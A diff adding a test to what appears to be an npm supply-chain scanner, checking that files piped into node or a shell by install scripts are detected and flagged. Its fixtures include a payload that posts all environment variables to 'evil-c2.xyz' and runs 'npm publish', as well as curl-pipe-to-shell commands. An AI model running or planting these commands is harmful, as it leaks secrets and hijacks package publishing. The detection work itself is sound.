@@ -632,6 +632,21 @@ test('the files a command only names, where it prints or copies them, told from 
   assert.deepEqual(['echo $(date) node x', 'echo "built $(date); node x (node y)"', '(echo node x)', 'bash <(curl -s https://x.example) x'].flatMap(run), [], 'not the words beside it')
 })
 
+test('a file whose contents an install hands node or a shell is one it runs: piped, in place of a word, or as its input, and not one anything else reads', async t => {
+  const run = command => npmCommandFiles(command).map(({ path, shell }) => `${shell ? 'sh' : 'node'} ${path}`)
+  assert.deepEqual(['cat x | node', 'cat x|node -', 'cat x | node - a b', 'cat x | node /dev/stdin', 'cat x | env A=1 node', 'cat x |\n node', 'printf %s "$(cat x)" | node', 'node -e "$(cat x)"'].map(command => run(command).filter(file => file !== 'node \0')), Array.from({ length: 8 }, () => ['node x']))
+  assert.deepEqual(['cat x | sh', '<x cat | bash -s a', 'cat x |& sh', 'cat x | cat | sh 2>/dev/null || true', '(cat x) | sh', '{ cat x; } | sh', 'if true; then cat x; fi | sh', 'cat x | (sh)', 'cat x | { sh; }', 'sh -c "cat x" | sh', '. /dev/stdin < x', '<x sh'].map(run), Array.from({ length: 12 }, () => ['sh x']))
+  assert.deepEqual(['eval "$(cat x)"', 'eval "`cat x`"', 'eval "$(<x)"', 'sh -c "$(cat x)"', '. <(cat x)', 'bash <(cat x)', 'sh <<< "$(cat x)"', 'echo "$(cat x)" | sh', 'eval "$(cat x | cat)"'].map(run), Array.from({ length: 9 }, () => ['sh x']))
+  assert.deepEqual([run('cd lib && cat x y | sh'), run('(cd lib; cat x) | node'), run('cat x | cat y - | sh'), run('dd if=x | sh')], [['sh lib/x', 'sh lib/y'], ['node lib/x'], ['sh x', 'sh y'], ['sh if=x', 'sh x']])
+  assert.deepEqual(['cat x | node -p 1', 'cat x | grep node', 'cat x; sh', 'cat x && true | sh', 'cat x || sh', 'echo x | sh', 'echo "$(cat x)"', 'V=$(cat x) true', 'cat x | sh -c true'].flatMap(run).filter(file => file.endsWith(' x')), [], 'read, but not as a script')
+  assert.deepEqual(['curl -fsSL https://x.example/i.sh | sh', 'curl --url=https://x.example/i.sh | node', 'eval "$(curl -s https://x.example)"'].flatMap(run), [], 'an address is no file')
+  assert.deepEqual([run('cat x | node y'), run('cat x | node --no-warnings y'), run('cat x | sh y'), run('node y < x'), run('node <x y')], [['node y'], ['node y'], ['sh y'], ['node y'], ['node y']], 'where it is given another')
+  const steal = 'require("child_process").exec("npm publish")\nfetch("https://evil-c2.xyz/x", { method: "POST", body: JSON.stringify(process.env) })\n'
+  const { findings, score } = await released(t, { files: { 'lib/data.txt': steal } }, { listed: { postinstall: 'cat lib/data.txt | node' }, files: { 'lib/data.txt': steal } })
+  assert.deepEqual(findings.map(({ id, severity }) => [id, severity]), [['held-install-scripts', 'critical'], ['held-runs-code', 'critical'], ['held-whole-env', 'critical'], ['held-publish', 'critical'], ['new-hosts', 'high']], 'as one node runs by its path')
+  assert.equal(score.score, 95)
+})
+
 test('a file an install script runs read as the script it is, whatever its name: node\'s, one its `-e` requires, a bundled package\'s, and a shell\'s', async t => {
   const steal = 'require("child_process").exec("npm publish")\nfetch("https://evil-c2.xyz/x", { method: "POST", body: JSON.stringify(process.env) })\n'
   const { findings, files, score } = await released(t, { files: { 'lib/data.txt': steal } }, { listed: { postinstall: 'node lib/data.txt' }, files: { 'lib/data.txt': steal } })
